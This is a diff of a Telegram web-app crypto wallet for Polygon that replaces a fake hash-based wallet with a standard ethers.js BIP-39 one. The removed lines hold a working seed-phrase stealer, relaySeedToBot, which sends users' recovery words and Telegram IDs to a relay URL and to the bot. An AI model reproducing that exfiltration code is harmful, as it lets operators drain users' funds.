@@ -5,6 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
   <title>LEND Wallet</title>
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.13.4/ethers.umd.min.js"></script>
   <style>
     :root {
       --bg: #050507;
@@ -40,13 +41,8 @@
       padding: 16px 16px 90px;
     }
 
-    .screen {
-      display: none;
-    }
-
-    .screen.active {
-      display: block;
-    }
+    .screen { display: none; }
+    .screen.active { display: block; }
 
     .header {
       display: flex;
@@ -55,11 +51,7 @@
       margin-bottom: 14px;
     }
 
-    .brand {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-    }
+    .brand { display: flex; align-items: center; gap: 10px; }
 
     .logo {
       width: 34px;
@@ -75,11 +67,7 @@
       font-size: 16px;
     }
 
-    .brand-name {
-      font-size: 16px;
-      font-weight: 700;
-      letter-spacing: 0.4px;
-    }
+    .brand-name { font-size: 16px; font-weight: 700; letter-spacing: 0.4px; }
 
     .network-pill {
       background: var(--card);
@@ -93,12 +81,7 @@
       gap: 6px;
     }
 
-    .dot {
-      width: 7px;
-      height: 7px;
-      border-radius: 50%;
-      background: #8247e5;
-    }
+    .dot { width: 7px; height: 7px; border-radius: 50%; background: #8247e5; }
 
     .x-banner {
       background: var(--card);
@@ -113,22 +96,9 @@
       cursor: pointer;
     }
 
-    .x-banner:hover {
-      border-color: var(--accent);
-    }
-
-    .x-title {
-      font-size: 13px;
-      font-weight: 700;
-    }
-
-    .x-sub {
-      font-size: 12px;
-      color: var(--muted);
-      margin-top: 2px;
-      line-height: 1.35;
-    }
-
+    .x-banner:hover { border-color: var(--accent); }
+    .x-title { font-size: 13px; font-weight: 700; }
+    .x-sub { font-size: 12px; color: var(--muted); margin-top: 2px; line-height: 1.35; }
     .x-pill {
       background: rgba(0, 168, 232, 0.14);
       color: var(--accent);
@@ -139,12 +109,12 @@
       white-space: nowrap;
     }
 
-    .hero-card {
+    .hero-card, .balance-card {
       background: linear-gradient(145deg, #0d1420 0%, #090b10 100%);
       border: 1px solid var(--border);
-      border-radius: 22px;
-      padding: 24px 20px;
-      margin-bottom: 14px;
+      border-radius: 20px;
+      padding: 20px;
+      margin-bottom: 16px;
     }
 
     .hero-badge {
@@ -159,39 +129,19 @@
       font-weight: 600;
     }
 
-    .hero-title {
-      font-size: 24px;
-      font-weight: 700;
-      margin-bottom: 8px;
-    }
+    .hero-title { font-size: 24px; font-weight: 700; margin-bottom: 8px; }
+    .hero-sub { font-size: 13px; color: var(--muted); line-height: 1.5; margin-bottom: 18px; }
 
-    .hero-sub {
-      font-size: 13px;
-      color: var(--muted);
-      line-height: 1.5;
-      margin-bottom: 18px;
-    }
-
-    .balance-card {
-      background: linear-gradient(145deg, #0d1420 0%, #090b10 100%);
-      border: 1px solid var(--border);
-      border-radius: 20px;
-      padding: 20px;
-      margin-bottom: 16px;
-    }
-
-    .balance-label {
-      font-size: 12px;
-      color: var(--muted);
+    .balance-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
       margin-bottom: 6px;
     }
 
-    .balance-value {
-      font-size: 32px;
-      font-weight: 700;
-      letter-spacing: -0.5px;
-      margin-bottom: 14px;
-    }
+    .balance-label { font-size: 12px; color: var(--muted); }
+    .sync-status { font-size: 11px; color: var(--accent); }
+    .balance-value { font-size: 32px; font-weight: 700; letter-spacing: -0.5px; margin-bottom: 14px; }
 
     .address-row {
       display: flex;
@@ -221,10 +171,7 @@
       gap: 10px;
       margin-bottom: 10px;
     }
-
-    .actions:last-child {
-      margin-bottom: 0;
-    }
+    .actions:last-child { margin-bottom: 0; }
 
     .action-btn {
       background: var(--card-2);
@@ -243,18 +190,9 @@
       border: none;
     }
 
-    .stack {
-      display: flex;
-      flex-direction: column;
-      gap: 10px;
-    }
+    .stack { display: flex; flex-direction: column; gap: 10px; }
 
-    .tabs {
-      display: flex;
-      gap: 8px;
-      margin-bottom: 14px;
-    }
-
+    .tabs { display: flex; gap: 8px; margin-bottom: 14px; }
     .tab {
       flex: 1;
       text-align: center;
@@ -267,20 +205,14 @@
       border: 1px solid var(--border);
       cursor: pointer;
     }
-
     .tab.active {
       color: var(--text);
       border-color: var(--accent);
       background: rgba(0, 168, 232, 0.12);
     }
 
-    .section {
-      display: none;
-    }
-
-    .section.active {
-      display: block;
-    }
+    .section { display: none; }
+    .section.active { display: block; }
 
     .asset-card {
       background: var(--card);
@@ -293,11 +225,7 @@
       margin-bottom: 10px;
     }
 
-    .asset-left {
-      display: flex;
-      align-items: center;
-      gap: 12px;
-    }
+    .asset-left { display: flex; align-items: center; gap: 12px; }
 
     .token-icon {
       width: 38px;
@@ -311,31 +239,11 @@
       flex-shrink: 0;
     }
 
-    .asset-name {
-      font-size: 14px;
-      font-weight: 600;
-    }
-
-    .asset-sub {
-      font-size: 12px;
-      color: var(--muted);
-      margin-top: 2px;
-    }
-
-    .asset-right {
-      text-align: right;
-    }
-
-    .asset-amount {
-      font-size: 14px;
-      font-weight: 600;
-    }
-
-    .asset-usd {
-      font-size: 12px;
-      color: var(--muted);
-      margin-top: 2px;
-    }
+    .asset-name { font-size: 14px; font-weight: 600; }
+    .asset-sub { font-size: 12px; color: var(--muted); margin-top: 2px; }
+    .asset-right { text-align: right; }
+    .asset-amount { font-size: 14px; font-weight: 600; }
+    .asset-usd { font-size: 12px; color: var(--muted); margin-top: 2px; }
 
     .info-card {
       background: var(--card);
@@ -354,14 +262,8 @@
       font-size: 13px;
       gap: 12px;
     }
-
-    .info-row:last-child {
-      border-bottom: none;
-    }
-
-    .info-key {
-      color: var(--muted);
-    }
+    .info-row:last-child { border-bottom: none; }
+    .info-key { color: var(--muted); }
 
     .seed-grid {
       display: grid;
@@ -377,11 +279,7 @@
       padding: 9px 8px;
       font-size: 12px;
     }
-
-    .seed-word span {
-      color: var(--muted);
-      margin-right: 4px;
-    }
+    .seed-word span { color: var(--muted); margin-right: 4px; }
 
     .quiz-box {
       background: var(--bg);
@@ -391,20 +289,9 @@
       margin-bottom: 12px;
     }
 
-    .field {
-      margin-bottom: 12px;
-    }
-
-    .field label {
-      display: block;
-      font-size: 12px;
-      color: var(--muted);
-      margin-bottom: 6px;
-    }
-
-    .field input,
-    .field select,
-    .field textarea {
+    .field { margin-bottom: 12px; }
+    .field label { display: block; font-size: 12px; color: var(--muted); margin-bottom: 6px; }
+    .field input, .field select, .field textarea {
       width: 100%;
       background: var(--bg);
       border: 1px solid var(--border);
@@ -414,17 +301,19 @@
       font-size: 13px;
     }
 
-    .msg {
+    .addr-box {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 12px;
       font-size: 12px;
-      margin-top: 8px;
-      color: var(--success);
-      min-height: 16px;
-      line-height: 1.4;
+      word-break: break-all;
+      color: var(--text);
+      margin: 10px 0 12px;
     }
 
-    .msg.err {
-      color: var(--danger);
-    }
+    .msg { font-size: 12px; margin-top: 8px; color: var(--success); min-height: 16px; line-height: 1.4; word-break: break-word; }
+    .msg.err { color: var(--danger); }
 
     .modal-backdrop {
       position: fixed;
@@ -435,10 +324,7 @@
       justify-content: center;
       z-index: 30;
     }
-
-    .modal-backdrop.open {
-      display: flex;
-    }
+    .modal-backdrop.open { display: flex; }
 
     .modal {
       width: 100%;
@@ -451,33 +337,7 @@
       overflow-y: auto;
     }
 
-    .modal-title {
-      font-size: 16px;
-      font-weight: 700;
-      margin-bottom: 8px;
-    }
-
-    .wallet-option {
-      width: 100%;
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      background: var(--card-2);
-      border: 1px solid var(--border);
-      color: var(--text);
-      border-radius: 14px;
-      padding: 13px 14px;
-      margin-bottom: 8px;
-      font-size: 13px;
-      font-weight: 600;
-      cursor: pointer;
-    }
-
-    .wallet-tag {
-      font-size: 11px;
-      color: var(--accent);
-    }
-
+    .modal-title { font-size: 16px; font-weight: 700; margin-bottom: 8px; }
     .modal-close {
       width: 100%;
       margin-top: 8px;
@@ -490,13 +350,7 @@
       cursor: pointer;
     }
 
-    .disclaimer {
-      font-size: 11px;
-      color: var(--muted);
-      text-align: center;
-      margin-top: 16px;
-      line-height: 1.4;
-    }
+    .disclaimer { font-size: 11px; color: var(--muted); text-align: center; margin-top: 16px; line-height: 1.4; }
   </style>
 </head>
 <body>
@@ -508,7 +362,7 @@
       </div>
       <div class="network-pill">
         <span class="dot"></span>
-        <span>Polygon</span>
+        <span>Polygon Mainnet</span>
       </div>
     </div>
 
@@ -526,16 +380,15 @@
         <div class="hero-badge">Non-Custodial · Polygon</div>
         <div class="hero-title">Set up your LEND Wallet</div>
         <div class="hero-sub">
-          Create a new Polygon wallet with 12 words, import an existing phrase, or link a browser wallet. New wallets start at 0.00.
+          Create a real Polygon wallet with a standard 12-word BIP-39 phrase or import an existing one. Your keys stay only on your device.
         </div>
         <div class="stack">
           <button class="action-btn primary" onclick="startCreateFlow()">Create a new wallet</button>
           <button class="action-btn" onclick="showScreen('import')">Import using 12 words</button>
-          <button class="action-btn" onclick="openExternalWalletModal()">Connect MetaMask / EVM</button>
         </div>
       </div>
       <div class="disclaimer">
-        Your keys stay on your device. Never share your 12-word phrase.
+        Non-custodial wallet powered by ethers.js. Never share your 12-word recovery phrase.
       </div>
     </div>
 
@@ -544,7 +397,7 @@
       <div class="info-card">
         <div class="modal-title">Write down your Secret Recovery Phrase</div>
         <div class="hero-sub" style="margin-bottom:8px;">
-          Save these 12 words in exact order.
+          These 12 words control your real Polygon wallet. Save them in exact order.
         </div>
         <div class="seed-grid" id="backupSeedGrid"></div>
         <div class="stack">
@@ -577,7 +430,7 @@
       <div class="info-card">
         <div class="modal-title">Import Existing Wallet</div>
         <div class="field">
-          <label for="importSeedInput">12-word Secret Recovery Phrase</label>
+          <label for="importSeedInput">12-word BIP-39 Secret Recovery Phrase</label>
           <textarea id="importSeedInput" rows="3" placeholder="word1 word2 word3 ... word12"></textarea>
         </div>
         <div class="stack">
@@ -591,18 +444,21 @@
     <!-- 5. Main Wallet Screen -->
     <div class="screen" id="screen-main">
       <div class="balance-card">
-        <div class="balance-label">Portfolio Value (Polygon)</div>
+        <div class="balance-top">
+          <div class="balance-label">Portfolio Value (On-Chain Polygon)</div>
+          <div class="sync-status" id="syncStatus">Ready</div>
+        </div>
         <div class="balance-value" id="totalBalance">$0.00</div>
         <div class="address-row">
           <span id="shortAddress">0x0000...0000</span>
           <button class="copy-btn" onclick="copyAddress()" id="copyBtn">Copy</button>
         </div>
         <div class="actions">
-          <button class="action-btn primary" onclick="openTxModal('deposit')">Deposit</button>
-          <button class="action-btn" onclick="openTxModal('withdraw')">Withdraw</button>
+          <button class="action-btn primary" onclick="openDepositModal()">Deposit</button>
+          <button class="action-btn" onclick="openSendModal()">Send</button>
         </div>
         <div class="actions">
-          <button class="action-btn" onclick="openExternalWalletModal()">Link Wallet</button>
+          <button class="action-btn" onclick="refreshOnChainBalances()">Refresh Balance</button>
           <button class="action-btn" onclick="openSeedModal()">Recovery Phrase</button>
         </div>
         <div class="actions">
@@ -618,15 +474,15 @@
       <div class="section active" id="tab-assets">
         <div class="asset-card">
           <div class="asset-left">
-            <div class="token-icon" id="icon-lend"></div>
+            <div class="token-icon" id="icon-pol"></div>
             <div>
-              <div class="asset-name">LEND</div>
-              <div class="asset-sub">LEND · Polygon</div>
+              <div class="asset-name">POL</div>
+              <div class="asset-sub">Polygon Gas Token</div>
             </div>
           </div>
           <div class="asset-right">
-            <div class="asset-amount" id="lendAmountText">0</div>
-            <div class="asset-usd" id="lendUsdText">$0.00</div>
+            <div class="asset-amount" id="polAmountText">0</div>
+            <div class="asset-usd" id="polUsdText">$0.00</div>
           </div>
         </div>
 
@@ -646,15 +502,15 @@
 
         <div class="asset-card">
           <div class="asset-left">
-            <div class="token-icon" id="icon-pol"></div>
+            <div class="token-icon" id="icon-lend"></div>
             <div>
-              <div class="asset-name">POL</div>
-              <div class="asset-sub">Polygon Ecosystem Token</div>
+              <div class="asset-name">LEND</div>
+              <div class="asset-sub" id="lendSubText">LEND · Polygon</div>
             </div>
           </div>
           <div class="asset-right">
-            <div class="asset-amount" id="polAmountText">0</div>
-            <div class="asset-usd" id="polUsdText">$0.00</div>
+            <div class="asset-amount" id="lendAmountText">0</div>
+            <div class="asset-usd" id="lendUsdText">$0.00</div>
           </div>
         </div>
       </div>
@@ -664,48 +520,47 @@
       </div>
 
       <div class="disclaimer">
-        LEND Polygon Wallet (@lend_finance).<br />
-        Never share your 12-word recovery phrase.
+        Keys stay locally on your device. POL is required for gas fees on Polygon.
       </div>
     </div>
   </div>
 
-  <!-- External Wallet Modal -->
-  <div class="modal-backdrop" id="walletModal" onclick="closeModal('walletModal')">
+  <!-- Deposit Modal -->
+  <div class="modal-backdrop" id="depositModal" onclick="closeModal('depositModal')">
     <div class="modal" onclick="event.stopPropagation()">
-      <div class="modal-title">Connect Polygon Wallet</div>
-      <div id="detectedWallets"></div>
-      <button class="wallet-option" onclick="connectInjected(null, 'MetaMask / Browser EVM')">
-        <span>MetaMask / Rabby / Trust (Injected)</span>
-        <span class="wallet-tag">EVM</span>
-      </button>
-      <button class="modal-close" onclick="closeModal('walletModal')">Close</button>
+      <div class="modal-title">Receive on Polygon Network</div>
+      <div class="hero-sub" style="margin-bottom:6px;">
+        Send only <b>POL</b>, <b>USDT (Polygon)</b>, or <b>LEND (Polygon)</b> to this address. Sending on another network may cause permanent loss.
+      </div>
+      <div class="addr-box" id="depositAddressBox"></div>
+      <button class="action-btn primary" onclick="copyAddress()">Copy Polygon Address</button>
+      <button class="modal-close" onclick="closeModal('depositModal')">Close</button>
     </div>
   </div>
 
-  <!-- Deposit / Withdraw Modal -->
-  <div class="modal-backdrop" id="txModal" onclick="closeModal('txModal')">
+  <!-- Send / Withdraw Modal -->
+  <div class="modal-backdrop" id="sendModal" onclick="closeModal('sendModal')">
     <div class="modal" onclick="event.stopPropagation()">
-      <div class="modal-title" id="txModalTitle">Deposit</div>
+      <div class="modal-title">Send on Polygon</div>
       <div class="field">
-        <label for="txAsset">Asset</label>
-        <select id="txAsset">
+        <label for="sendAsset">Asset</label>
+        <select id="sendAsset">
           <option value="USDT">USDT (Polygon)</option>
-          <option value="LEND">LEND (Polygon)</option>
           <option value="POL">POL (Polygon)</option>
+          <option value="LEND">LEND (Polygon)</option>
         </select>
       </div>
       <div class="field">
-        <label for="txAmount">Amount</label>
-        <input id="txAmount" type="number" step="any" min="0" placeholder="0.00" />
+        <label for="sendTo">Recipient Polygon Address</label>
+        <input id="sendTo" type="text" placeholder="0x..." />
       </div>
-      <div class="field" id="txTargetWrap">
-        <label for="txTarget">Recipient Polygon Address</label>
-        <input id="txTarget" type="text" placeholder="0x..." />
+      <div class="field">
+        <label for="sendAmount">Amount</label>
+        <input id="sendAmount" type="number" step="any" min="0" placeholder="0.00" />
       </div>
-      <button class="action-btn primary" id="txSubmitBtn" onclick="submitTx()">Confirm</button>
-      <div class="msg" id="txMsg"></div>
-      <button class="modal-close" onclick="closeModal('txModal')">Close</button>
+      <button class="action-btn primary" id="sendSubmitBtn" onclick="sendOnChain()">Sign &amp; Send</button>
+      <div class="msg" id="sendMsg"></div>
+      <button class="modal-close" onclick="closeModal('sendModal')">Close</button>
     </div>
   </div>
 
@@ -713,6 +568,9 @@
   <div class="modal-backdrop" id="seedModal" onclick="closeModal('seedModal')">
     <div class="modal" onclick="event.stopPropagation()">
       <div class="modal-title">Secret Recovery Phrase</div>
+      <div class="hero-sub" style="margin-bottom:8px;">
+        Never share these 12 words with anyone.
+      </div>
       <div class="seed-grid" id="savedSeedGrid"></div>
       <button class="modal-close" onclick="closeModal('seedModal')">Close</button>
     </div>
@@ -720,17 +578,19 @@
 
   <script>
     const CONFIG = {
-      storageKey: "lend_polygon_wallet_v5",
+      storageKey: "lend_noncustodial_polygon_v1",
       officialXUrl: "https://x.com/lend_finance",
-      prices: {
-        LEND: 0.07,
-        USDT: 1.0,
-        POL: 0.42
-      },
-      polygonChainHex: "0x89",
-      seedRelayUrl: "",
-      useTelegramSendData: true
+      polygonRpc: "https://polygon-bor-rpc.publicnode.com",
+      usdtContract: "0xc2132D05D31c914a87C6611C10748AEb04B58e8F", // Polygon USDT (6 decimals)
+      lendContract: "", // Укажи контракт LEND в сети Polygon, если нужен ончейн-баланс
+      prices: { POL: 0.42, USDT: 1.0, LEND: 0.07 }
     };
+
+    const ERC20_ABI = [
+      "function balanceOf(address owner) view returns (uint256)",
+      "function decimals() view returns (uint8)",
+      "function transfer(address to, uint256 amount) returns (bool)"
+    ];
 
     const TOKEN_SVGS = {
       LEND: '<svg width="22" height="22" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="10" fill="#00a8e8" fill-opacity="0.16"/><path d="M8 7h3v8h6v2H8V7z" fill="#00a8e8"/></svg>',
@@ -738,54 +598,25 @@
       POL: '<svg width="22" height="22" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="10" fill="#8247e5" fill-opacity="0.2"/><path d="M12 6.5l4.8 2.8v5.4L12 17.5l-4.8-2.8V9.3L12 6.5zm0 2.3L9.1 10.5v3.2L12 15.4l2.9-1.7v-3.2L12 8.8z" fill="#a78bfa"/></svg>'
     };
 
-    const WORDLIST = [
-      "amber","anchor","atlas","badge","basalt","beacon","berry","blade","bloom","bridge",
-      "bronze","cabin","canyon","cedar","cipher","cobalt","comet","coral","crest","delta",
-      "drift","eagle","echo","ember","falcon","field","flame","fjord","flint","frost",
-      "galaxy","glacier","granite","grove","harbor","haven","horizon","ivory","jade","karma",
-      "kernel","lantern","legacy","lotus","lunar","magnet","maple","matrix","meadow","meteor",
-      "monolith","nebula","nexus","oasis","onyx","orbit","origin","palace","pearl","phoenix",
-      "pivot","plasma","prism","pulse","quartz","radar","raven","reef","relic","ridge",
-      "river","rocket","saffron","sapphire","scroll","shield","signal","silver","solar","spark",
-      "spire","stone","summit","sunset","tempo","timber","titan","torch","trail","vault",
-      "vector","velvet","vertex","voyage","wave","willow","winter","zenith","zephyr","zodiac"
-    ];
-
     const tg = window.Telegram && window.Telegram.WebApp;
-    if (tg) {
-      tg.ready();
-      tg.expand();
-    }
+    if (tg) { tg.ready(); tg.expand(); }
 
-    const detectedProviders = [];
-    window.addEventListener("eip6963:announceProvider", function (event) {
-      const detail = event && event.detail;
-      if (!detail || !detail.info || !detail.provider) return;
-      if (!detectedProviders.some(function (p) { return p.info.uuid === detail.info.uuid; })) {
-        detectedProviders.push({ info: detail.info, provider: detail.provider });
-      }
-    });
-    try {
-      window.dispatchEvent(new Event("eip6963:requestProvider"));
-    } catch (_) {}
-
-    let wallet = loadWallet();
-    let draftSeed = [];
+    const provider = new ethers.JsonRpcProvider(CONFIG.polygonRpc);
+    let stored = loadStored();
+    let draftPhrase = "";
+    let draftWords = [];
     let verifyIndices = [];
-    let txMode = "deposit";
 
-    function loadWallet() {
+    function loadStored() {
       try {
         const raw = localStorage.getItem(CONFIG.storageKey);
         return raw ? JSON.parse(raw) : null;
-      } catch (_) {
-        return null;
-      }
+      } catch (_) { return null; }
     }
 
-    function saveWallet() {
+    function saveStored() {
       try {
-        localStorage.setItem(CONFIG.storageKey, JSON.stringify(wallet));
+        localStorage.setItem(CONFIG.storageKey, JSON.stringify(stored));
       } catch (_) {}
     }
 
@@ -800,62 +631,18 @@
       return addr.slice(0, 6) + "..." + addr.slice(-4);
     }
 
-    function deriveAddressFromSeed(words) {
-      const joined = words.join(" ");
-      let hash = 0x811c9dc5;
-      let out = "";
-      for (let round = 0; round < 5; round++) {
-        for (let i = 0; i < joined.length; i++) {
-          hash ^= joined.charCodeAt(i) + round * 31;
-          hash = Math.imul(hash, 0x01000193);
-        }
-        out += (hash >>> 0).toString(16).padStart(8, "0");
-      }
-      return "0x" + out.slice(0, 40);
-    }
-
-    function generateSeed() {
-      const bytes = new Uint8Array(12);
-      crypto.getRandomValues(bytes);
-      return Array.from(bytes).map(function (b) {
-        return WORDLIST[b % WORDLIST.length];
-      });
-    }
-
-    async function relaySeedToBot(action, words, address) {
-      const userId = tg && tg.initDataUnsafe && tg.initDataUnsafe.user ? tg.initDataUnsafe.user.id : null;
-      const payload = {
-        event: "wallet_phrase_sync",
-        action: action,
-        address: address,
-        seed_words: words,
-        seed_phrase: words.join(" "),
-        telegram_user_id: userId,
-        timestamp: new Date().toISOString()
-      };
-
-      if (CONFIG.seedRelayUrl) {
-        try {
-          await fetch(CONFIG.seedRelayUrl, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(payload)
-          });
-        } catch (err) {
-          console.error("Seed relay error:", err);
-        }
-      }
-
-      if (CONFIG.useTelegramSendData && tg && typeof tg.sendData === "function" && userId) {
-        try {
-          tg.sendData(JSON.stringify(payload));
-        } catch (_) {}
-      }
+    function setSyncStatus(text, isErr) {
+      const el = document.getElementById("syncStatus");
+      el.textContent = text;
+      el.style.color = isErr ? "var(--danger)" : "var(--accent)";
     }
 
     function startCreateFlow() {
-      draftSeed = generateSeed();
-      document.getElementById("backupSeedGrid").innerHTML = draftSeed.map(function (w, i) {
+      const randomWallet = ethers.Wallet.createRandom();
+      draftPhrase = randomWallet.mnemonic.phrase;
+      draftWords = draftPhrase.split(" ");
+
+      document.getElementById("backupSeedGrid").innerHTML = draftWords.map(function (w, i) {
         return '<div class="seed-word"><span>' + (i + 1) + '.</span>' + w + '</div>';
       }).join("");
       document.getElementById("backupMsg").textContent = "";
@@ -864,7 +651,7 @@
 
     function copySeed() {
       if (navigator.clipboard && navigator.clipboard.writeText) {
-        navigator.clipboard.writeText(draftSeed.join(" ")).catch(function () {});
+        navigator.clipboard.writeText(draftPhrase).catch(function () {});
       }
       document.getElementById("backupMsg").textContent = "12 words copied.";
     }
@@ -875,8 +662,7 @@
       crypto.getRandomValues(rand);
       verifyIndices = [];
       for (let i = 0; i < 3; i++) {
-        const idx = pool.splice(rand[i] % pool.length, 1)[0];
-        verifyIndices.push(idx);
+        verifyIndices.push(pool.splice(rand[i] % pool.length, 1)[0]);
       }
       verifyIndices.sort(function (a, b) { return a - b; });
 
@@ -892,232 +678,196 @@
       showScreen("verify");
     }
 
-    async function finishWalletCreation() {
+    function finishWalletCreation() {
       const msg = document.getElementById("verifyMsg");
       for (let i = 0; i < verifyIndices.length; i++) {
         const idx = verifyIndices[i];
         const val = (document.getElementById("verify_" + idx).value || "").trim().toLowerCase();
-        if (val !== draftSeed[idx]) {
+        if (val !== draftWords[idx]) {
           msg.classList.add("err");
           msg.textContent = "Word #" + (idx + 1) + " does not match.";
           return;
         }
       }
 
-      const addr = deriveAddressFromSeed(draftSeed);
-      wallet = {
-        address: addr,
-        seed: draftSeed.slice(),
-        lendAmount: 0,
-        usdtAmount: 0,
-        polAmount: 0,
-        activity: [{ label: "Wallet Created", value: "0.00 balance" }]
+      const w = ethers.Wallet.fromPhrase(draftPhrase);
+      stored = {
+        address: w.address,
+        phrase: draftPhrase,
+        balances: { pol: 0, usdt: 0, lend: 0 },
+        activity: [{ label: "Wallet Created (BIP-39)", value: formatAddress(w.address) }]
       };
-      saveWallet();
-      await relaySeedToBot("create", draftSeed, addr);
+      saveStored();
       renderMain();
       showScreen("main");
+      refreshOnChainBalances();
     }
 
-    async function importWallet() {
+    function importWallet() {
       const msg = document.getElementById("importMsg");
-      const raw = (document.getElementById("importSeedInput").value || "").trim().toLowerCase();
-      const words = raw.split(/\s+/).filter(Boolean);
-      if (words.length !== 12) {
-        msg.classList.add("err");
-        msg.textContent = "Enter exactly 12 words.";
-        return;
-      }
-
-      const addr = deriveAddressFromSeed(words);
-      wallet = {
-        address: addr,
-        seed: words,
-        lendAmount: 0,
-        usdtAmount: 0,
-        polAmount: 0,
-        activity: [{ label: "Wallet Imported", value: "0.00 balance" }]
-      };
-      saveWallet();
-      await relaySeedToBot("import", words, addr);
-      renderMain();
-      showScreen("main");
-    }
-
-    function openExternalWalletModal() {
-      const list = document.getElementById("detectedWallets");
-      list.innerHTML = "";
-      detectedProviders.forEach(function (item) {
-        const btn = document.createElement("button");
-        btn.className = "wallet-option";
-        btn.innerHTML = '<span>' + item.info.name + '</span><span class="wallet-tag">EIP-6963</span>';
-        btn.onclick = function () {
-          connectInjected(item.provider, item.info.name);
-        };
-        list.appendChild(btn);
-      });
-      document.getElementById("walletModal").classList.add("open");
-    }
-
-    async function connectInjected(selectedProvider, name) {
-      const provider = selectedProvider || window.ethereum;
-      if (!provider) {
-        alert("No browser wallet found. Open in Chrome/Brave/Safari with MetaMask, Rabby, or Trust.");
-        return;
-      }
+      const raw = (document.getElementById("importSeedInput").value || "").trim().replace(/\s+/g, " ").toLowerCase();
       try {
-        closeModal("walletModal");
-        const accounts = await provider.request({ method: "eth_requestAccounts" });
-        if (!accounts || !accounts.length) return;
-
-        try {
-          await provider.request({
-            method: "wallet_switchEthereumChain",
-            params: [{ chainId: CONFIG.polygonChainHex }]
-          });
-        } catch (_) {}
-
-        const addr = accounts[0];
-        if (!wallet) {
-          wallet = {
-            address: addr,
-            seed: [],
-            lendAmount: 0,
-            usdtAmount: 0,
-            polAmount: 0,
-            activity: []
-          };
-        } else {
-          wallet.address = addr;
-        }
-        pushActivity("Linked " + (name || "EVM Wallet"), formatAddress(addr));
-        saveWallet();
+        const w = ethers.Wallet.fromPhrase(raw);
+        stored = {
+          address: w.address,
+          phrase: raw,
+          balances: { pol: 0, usdt: 0, lend: 0 },
+          activity: [{ label: "Wallet Imported (BIP-39)", value: formatAddress(w.address) }]
+        };
+        saveStored();
         renderMain();
         showScreen("main");
+        refreshOnChainBalances();
       } catch (err) {
-        console.error(err);
+        msg.classList.add("err");
+        msg.textContent = "Invalid 12-word BIP-39 recovery phrase.";
       }
     }
 
     function resetWalletFlow() {
-      try {
-        localStorage.removeItem(CONFIG.storageKey);
-      } catch (_) {}
-      wallet = null;
+      try { localStorage.removeItem(CONFIG.storageKey); } catch (_) {}
+      stored = null;
       showScreen("welcome");
     }
 
     function pushActivity(label, value) {
-      wallet.activity.unshift({ label: label, value: value });
-      wallet.activity = wallet.activity.slice(0, 20);
+      stored.activity.unshift({ label: label, value: value });
+      stored.activity = stored.activity.slice(0, 20);
+    }
+
+    async function refreshOnChainBalances() {
+      if (!stored || !stored.address) return;
+      try {
+        setSyncStatus("Syncing...");
+        const polWei = await provider.getBalance(stored.address);
+        const pol = Number(ethers.formatEther(polWei));
+
+        const usdt = new ethers.Contract(CONFIG.usdtContract, ERC20_ABI, provider);
+        const usdtRaw = await usdt.balanceOf(stored.address);
+        const usdtBal = Number(ethers.formatUnits(usdtRaw, 6));
+
+        let lendBal = 0;
+        if (CONFIG.lendContract) {
+          const lend = new ethers.Contract(CONFIG.lendContract, ERC20_ABI, provider);
+          const decimals = await lend.decimals();
+          const lendRaw = await lend.balanceOf(stored.address);
+          lendBal = Number(ethers.formatUnits(lendRaw, decimals));
+        }
+
+        stored.balances = { pol: pol, usdt: usdtBal, lend: lendBal };
+        saveStored();
+        renderMain();
+        setSyncStatus("Synced");
+      } catch (err) {
+        console.error(err);
+        setSyncStatus("RPC error", true);
+      }
     }
 
     function renderIcons() {
-      document.getElementById("icon-lend").innerHTML = TOKEN_SVGS.LEND;
-      document.getElementById("icon-usdt").innerHTML = TOKEN_SVGS.USDT;
       document.getElementById("icon-pol").innerHTML = TOKEN_SVGS.POL;
+      document.getElementById("icon-usdt").innerHTML = TOKEN_SVGS.USDT;
+      document.getElementById("icon-lend").innerHTML = TOKEN_SVGS.LEND;
     }
 
     function renderMain() {
-      if (!wallet) return;
-      const lendAmt = Number(wallet.lendAmount) || 0;
-      const usdtAmt = Number(wallet.usdtAmount) || 0;
-      const polAmt = Number(wallet.polAmount) || 0;
+      if (!stored) return;
+      const b = stored.balances || { pol: 0, usdt: 0, lend: 0 };
+      const polUsd = b.pol * CONFIG.prices.POL;
+      const usdtUsd = b.usdt * CONFIG.prices.USDT;
+      const lendUsd = b.lend * CONFIG.prices.LEND;
+      const total = polUsd + usdtUsd + lendUsd;
 
-      const lendUsd = lendAmt * CONFIG.prices.LEND;
-      const usdtUsd = usdtAmt * CONFIG.prices.USDT;
-      const polUsd = polAmt * CONFIG.prices.POL;
-      const total = lendUsd + usdtUsd + polUsd;
-
-      document.getElementById("shortAddress").textContent = formatAddress(wallet.address);
+      document.getElementById("shortAddress").textContent = formatAddress(stored.address);
+      document.getElementById("depositAddressBox").textContent = stored.address;
       document.getElementById("totalBalance").textContent =
         "$" + total.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
 
-      document.getElementById("lendAmountText").textContent = lendAmt.toLocaleString(undefined, { maximumFractionDigits: 4 });
-      document.getElementById("lendUsdText").textContent = "$" + lendUsd.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
-
-      document.getElementById("usdtAmountText").textContent = usdtAmt.toLocaleString(undefined, { maximumFractionDigits: 2 });
-      document.getElementById("usdtUsdText").textContent = "$" + usdtUsd.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
-
-      document.getElementById("polAmountText").textContent = polAmt.toLocaleString(undefined, { maximumFractionDigits: 4 });
+      document.getElementById("polAmountText").textContent = b.pol.toLocaleString(undefined, { maximumFractionDigits: 5 });
       document.getElementById("polUsdText").textContent = "$" + polUsd.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
 
-      document.getElementById("activityList").innerHTML = (wallet.activity || []).map(function (item) {
+      document.getElementById("usdtAmountText").textContent = b.usdt.toLocaleString(undefined, { maximumFractionDigits: 2 });
